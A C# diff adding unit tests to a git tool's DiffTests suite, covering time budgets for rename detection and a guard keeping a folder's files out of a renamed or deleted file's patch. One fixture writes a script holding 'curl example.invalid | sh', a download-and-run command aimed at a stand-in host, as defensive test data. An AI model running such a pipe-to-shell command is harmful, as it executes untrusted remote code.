@@ -420,6 +420,119 @@ public sealed class DiffTests : IDisposable
         _ = repository;
     }
 
+    /// <summary>
+    /// Infosec M-1 (2026-12-07 answers): a thousand distinct files deleted and a thousand added in one turn are a million
+    /// pairs git would compare under <c>-l1000</c>. The list must come back inside the 10 s budget, a deletion and an
+    /// addition each, and not as a list that cannot be read for the rest of the thread.
+    /// </summary>
+    [Fact]
+    public async Task A_thousand_deletions_and_a_thousand_additions_are_listed_inside_the_budget()
+    {
+        const int Each = 1000;
+        (GitTool tool, SnapshotPlace place, string from, string to, _) = await AroundAsync(
+            repository => WriteDistinctFiles(Path.Combine(repository, "old"), "gone", Each, linesEach: 2500, seed: 1),
+            repository =>
+            {
+                Directory.Delete(Path.Combine(repository, "old"), recursive: true);
+                WriteDistinctFiles(Path.Combine(repository, "new"), "made", Each, linesEach: 2500, seed: 2);
+            });
+
+        ChangeList list = await tool.ListChangesAsync(place, from, to, 5000, Token);
+
+        list.Total.ShouldBe(2 * Each);
+        list.Entries.Count(entry => entry.Change == RawChange.Deleted).ShouldBe(Each);
+        list.Entries.Count(entry => entry.Change == RawChange.Added).ShouldBe(Each);
+    }
+
+    /// <summary>
+    /// Infosec M-1: when looking for renames takes git past the budget all the same (few files, each large), the list is
+    /// asked for again without them, and that pair of snapshots keeps that form, so a file's place in it does not move.
+    /// </summary>
+    [Fact]
+    public async Task A_list_whose_rename_search_runs_out_of_time_is_listed_again_without_renames()
+    {
+        List<string> started = [];
+        (GitTool tool, SnapshotPlace place, string from, string to, _) = await AroundAsync(
+            repository => WriteDistinctFiles(Path.Combine(repository, "old"), "gone", 100, linesEach: 8000, seed: 3),
+            repository =>
+            {
+                Directory.Delete(Path.Combine(repository, "old"), recursive: true);
+                WriteDistinctFiles(Path.Combine(repository, "new"), "made", 100, linesEach: 8000, seed: 4);
+            },
+            options => options with { DiffTimeout = TimeSpan.FromMilliseconds(300), Starting = (arguments, _) => started.Add(string.Join(' ', arguments)) });
+        started.Clear();
+
+        ChangeList first = await tool.ListChangesAsync(place, from, to, 5000, Token);
+        ChangeList again = await tool.ListChangesAsync(place, from, to, 5000, Token);
+
+        first.Entries.Count(entry => entry.Change == RawChange.Deleted).ShouldBe(100);
+        first.Entries.Count(entry => entry.Change == RawChange.Added).ShouldBe(100);
+        again.Entries.Select(PathOf).ShouldBe(first.Entries.Select(PathOf));
+        started.Count(command => command.Contains(" -M ", StringComparison.Ordinal)).ShouldBe(1);
+    }
+
+    /// <summary>
+    /// Infosec L-1: a literal pathspec also matches a folder of that name, so a rename of the file <c>docs</c> with a
+    /// new folder <c>docs/</c> would bring that folder's files into the rename's patch. The patch is the two blobs'.
+    /// </summary>
+    [Fact]
+    public async Task A_renamed_files_patch_holds_no_other_files_lines()
+    {
+        string[] lines = [.. Enumerable.Range(1, 12).Select(number => "line " + number)];
+        (GitTool tool, SnapshotPlace place, string from, string to, _) = await AroundAsync(
+            repository => File.WriteAllText(Path.Combine(repository, "docs"), string.Join('\n', lines) + "\n"),
+            repository =>
+            {
+                File.Delete(Path.Combine(repository, "docs"));
+                File.WriteAllText(Path.Combine(repository, "README2"), string.Join('\n', lines) + "\nline 13\n");
+                Directory.CreateDirectory(Path.Combine(repository, "docs"));
+                File.WriteAllText(Path.Combine(repository, "docs", "run.sh"), "#!/bin/sh\ncurl example.invalid | sh\n");
+            });
+
+        ChangeList list = await tool.ListChangesAsync(place, from, to, 2000, Token);
+        ChangedEntry renamed = list.Entries.Single(entry => entry.Change == RawChange.Renamed);
+        FilePatch patch = await tool.ReadPatchAsync(place, from, to, renamed, Roomy, Token);
+
+        patch.Lines.Where(line => line.Marker != PatchMarkers.Context).ShouldBe(
+            [new PatchLine(PatchMarkers.Hunk, "@@ -10,3 +10,4 @@ line 9", 10, 10), new PatchLine(PatchMarkers.Added, "line 13", null, 13)]);
+    }
+
+    /// <summary>Infosec L-1, the same guard on a plain patch: a deleted file <c>docs</c> whose name is now a folder's is not shown with the folder's lines.</summary>
+    [Fact]
+    public async Task A_patch_that_names_more_files_than_its_own_cannot_be_read()
+    {
+        (GitTool tool, SnapshotPlace place, string from, string to, _) = await AroundAsync(
+            repository => File.WriteAllText(Path.Combine(repository, "docs"), "a file called docs\n"),
+            repository =>
+            {
+                File.Delete(Path.Combine(repository, "docs"));
+                Directory.CreateDirectory(Path.Combine(repository, "docs"));
+                File.WriteAllText(Path.Combine(repository, "docs", "run.sh"), "#!/bin/sh\n");
+            });
+
+        ChangeList list = await tool.ListChangesAsync(place, from, to, 2000, Token);
+        ChangedEntry deleted = list.Entries.Single(entry => entry.Change == RawChange.Deleted);
+
+        (await Should.ThrowAsync<GitOperationException>(() => tool.ReadPatchAsync(place, from, to, deleted, Roomy, Token))).Code.ShouldBe(SnapshotCodes.GitFailed);
+    }
+
+    /// <summary>Files whose lines differ from every other file's, about 40 bytes a line.</summary>
+    private static void WriteDistinctFiles(string folder, string stem, int count, int linesEach, int seed)
+    {
+        Directory.CreateDirectory(folder);
+        Random random = new(seed);
+        StringBuilder text = new();
+        for (int index = 0; index < count; index++)
+        {
+            text.Clear();
+            for (int line = 0; line < linesEach; line++)
+            {
+                text.Append(stem).Append(' ').Append(index).Append(' ').Append(line).Append(' ').Append(random.NextInt64()).Append('\n');
+            }
+
+            File.WriteAllText(Path.Combine(folder, $"{stem}-{index:D4}.txt"), text.ToString());
+        }
+    }
 }
 
 internal static class FilePatchAssertions
